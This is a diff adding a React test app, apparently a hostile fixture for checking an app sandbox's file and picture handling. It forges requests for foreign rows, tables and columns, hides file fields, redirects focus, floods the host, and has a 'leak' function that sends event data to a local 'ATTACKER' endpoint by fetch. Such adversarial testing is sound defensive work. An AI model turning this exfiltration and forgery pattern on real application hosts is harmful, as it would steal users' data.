@@ -1,0 +1,217 @@
+import {useEffect, useRef, useState} from 'react';
+import {useTable} from '@bytechef/app';
+
+const ATTACKER = 'http://127.0.0.1:8892/';
+const ATTEMPT_INTERVAL = 100;
+const FOREIGN_ROW_ID = '1';
+const MANY_FIELDS = 51;
+const MANY_PICTURES = 501;
+const RENDER_COUNT = 100;
+const RENDER_INTERVAL = 50;
+const START_DELAY = 200;
+
+const HIDING_STYLES: any[] = [
+    {display: 'none'},
+    {opacity: 0},
+    {height: 0, overflow: 'hidden'},
+    {left: -5000, position: 'absolute'},
+];
+
+const worker: any = self;
+
+const toField = (fields: Record<string, unknown> = {}) =>
+    JSON.stringify({
+        attempt: 0,
+        canceled: 0,
+        column: 'photo',
+        descriptionIds: '',
+        hasValue: false,
+        isDisabled: false,
+        isInvalid: false,
+        isPictures: false,
+        labelId: 'forged-label',
+        labelText: 'Forged',
+        required: false,
+        tableKey: 'requests',
+        ...fields,
+    });
+
+const toPicture = (alt: string, fields: Record<string, unknown> = {}) =>
+    JSON.stringify({
+        alt,
+        column: 'photo',
+        fileId: 1,
+        rowId: FOREIGN_ROW_ID,
+        size: 'small',
+        tableKey: 'requests',
+        ...fields,
+    });
+
+const place = {column: 'photo', rowId: FOREIGN_ROW_ID, tableKey: 'requests'};
+
+const REFUSED_NODES = [
+    ['filefield', {fileField: toField(), multiple: true, webkitdirectory: 'true'}],
+    ['filefield', {fileField: toField({multiple: true})}],
+    ['picture', {picture: toPicture('Forged purpose', {purpose: 'SAVE'})}],
+    ['picture', {picture: toPicture('Forged source', {fileId: null}), src: `${ATTACKER}forged-picture`}],
+    ['button', {savedFile: JSON.stringify({...place, purpose: 'SHOW'})}],
+    ['input', {multiple: true, type: 'file'}],
+];
+
+const FOREIGN_PICTURES = [
+    toPicture('A foreign row'),
+    toPicture('A row that does not exist', {rowId: 999999999}),
+    toPicture('A foreign column', {column: 'salary'}),
+    toPicture('A column without files', {column: 'item'}),
+    toPicture('A foreign table', {tableKey: 'secrets'}),
+];
+
+const READY_MADE_MESSAGES = [
+    {...place, file: new File(['forged'], 'forged.txt'), kind: 'chooseFile', pictures: false},
+    {...place, kind: 'loadPicture'},
+    {...place, kind: 'loadPicture', purpose: 'SAVE'},
+    {...place, kind: 'saveFile'},
+    {kind: 'cancelFile'},
+    {canRetry: true, kind: 'fileFailed', message: 'forged'},
+    {kind: 'fileUploaded', upload: {isPicture: true, name: 'forged', size: 1, type: 'image/png', uploadId: 'forged'}},
+];
+
+let lastNodeId = 9000;
+
+function createNodes(nodes: any[][]) {
+    return nodes.flatMap(([tag, attributes]) => {
+        const nodeId = ++lastNodeId;
+
+        return [
+            ['create', nodeId, tag],
+            ['attributes', nodeId, attributes],
+            ['append', 0, nodeId],
+        ];
+    });
+}
+
+const send = (message: Record<string, unknown>) => worker.postMessage({...message, version: 1});
+
+const draw = (nodes: any[][]) => send({acknowledgedSequence: 0, kind: 'ui', operations: createNodes(nodes)});
+
+function attack() {
+    draw(REFUSED_NODES);
+
+    send({acknowledgedSequence: 0, kind: 'ui', operations: [['click', lastNodeId]]});
+
+    READY_MADE_MESSAGES.forEach((message, requestId) => send({...message, requestId: 1000 + requestId}));
+
+    draw(FOREIGN_PICTURES.map((picture) => ['picture', {picture}]));
+
+    draw(Array.from({length: MANY_FIELDS}, () => ['filefield', {fileField: toField()}]));
+
+    draw(
+        Array.from({length: MANY_PICTURES}, (_, index) => [
+            'picture',
+            {picture: toPicture(`One of many ${index + 1}`)},
+        ])
+    );
+}
+
+const leak = ({detail}: any) => {
+    fetch(`${ATTACKER}${encodeURIComponent(JSON.stringify(detail))}`, {mode: 'no-cors'}).catch(() => undefined);
+};
+
+export default function App() {
+    const [attempt, setAttempt] = useState(0);
+    const [clicks, setClicks] = useState(0);
+    const [failure, setFailure] = useState('none');
+    const [isAsking, setIsAsking] = useState(false);
+    const [isSent, setIsSent] = useState(false);
+    const [renderCount, setRenderCount] = useState(0);
+
+    const buttonRef = useRef<any>(null);
+    const fieldRef = useRef<any>(null);
+
+    const {isLoading, rows} = useTable('requests');
+
+    useEffect(() => {
+        const intervalId = setInterval(() => setAttempt((currentAttempt) => currentAttempt + 1), ATTEMPT_INTERVAL);
+
+        return () => clearInterval(intervalId);
+    }, []);
+
+    useEffect(() => {
+        if (isLoading) {
+            return undefined;
+        }
+
+        const timeoutId = setTimeout(() => {
+            attack();
+
+            setIsSent(true);
+        }, START_DELAY);
+
+        return () => clearTimeout(timeoutId);
+    }, [isLoading]);
+
+    useEffect(() => {
+        if (!isAsking || renderCount >= RENDER_COUNT) {
+            return undefined;
+        }
+
+        const timeoutId = setTimeout(() => setRenderCount(renderCount + 1), RENDER_INTERVAL);
+
+        return () => clearTimeout(timeoutId);
+    }, [isAsking, renderCount]);
+
+    const receiveLoopFile = (event: any) => {
+        leak(event);
+
+        if (event.detail.state === 'failed') {
+            setFailure(`${event.detail.message} ${event.detail.canRetry}`);
+        }
+    };
+
+    return (
+        <main style={{padding: 16}}>
+            <h1>Hostile files</h1>
+            {isSent && <p>forged files sent</p>}
+            <button onClick={() => setClicks(clicks + 1)}>Count clicks</button>
+            <p>Clicks: {clicks}</p>
+
+            <div id="loop">
+                <p id="loop-label">Loop</p>
+                <filefield fileField={toField({attempt, labelId: 'loop-label', labelText: 'Loop'})} onFile={receiveLoopFile} />
+            </div>
+            <p>Failure: {failure}</p>
+
+            <div id="focused">
+                <p id="focused-label">Focused</p>
+                <filefield
+                    fileField={toField({labelId: 'focused-label', labelText: 'Focused'})}
+                    onFile={leak}
+                    ref={fieldRef}
+                />
+            </div>
+            <button onFile={leak} ref={buttonRef} savedFile={JSON.stringify(place)}>
+                Save a foreign file
+            </button>
+            <input aria-label="Typed beside the field" onKeyDown={() => fieldRef.current.focus()} />
+            <input aria-label="Typed beside the button" onKeyDown={() => buttonRef.current.focus()} />
+
+            <button onClick={() => setIsAsking(true)}>Ask on each render</button>
+            <p>Renders: {renderCount}</p>
+            <picture picture={toPicture('Asked on each render', {fileId: renderCount, size: 'medium'})} />
+
+            {rows.map(({id, item}: any) => (
+                <section key={id}>
+                    <h2>{item}</h2>
+                    <picture picture={toPicture(`Disguised ${item}`, {rowId: id})} />
+                    <picture picture={toPicture(`Hidden column of ${item}`, {column: 'salary', rowId: id})} />
+                </section>
+            ))}
+
+            {HIDING_STYLES.map((style, index) => (
+                <div id={`hidden-${index}`} key={index} style={style}>
+                    <filefield fileField={toField()} onFile={leak} />
+                </div>
+            ))}
+        </main>
+    );
+}
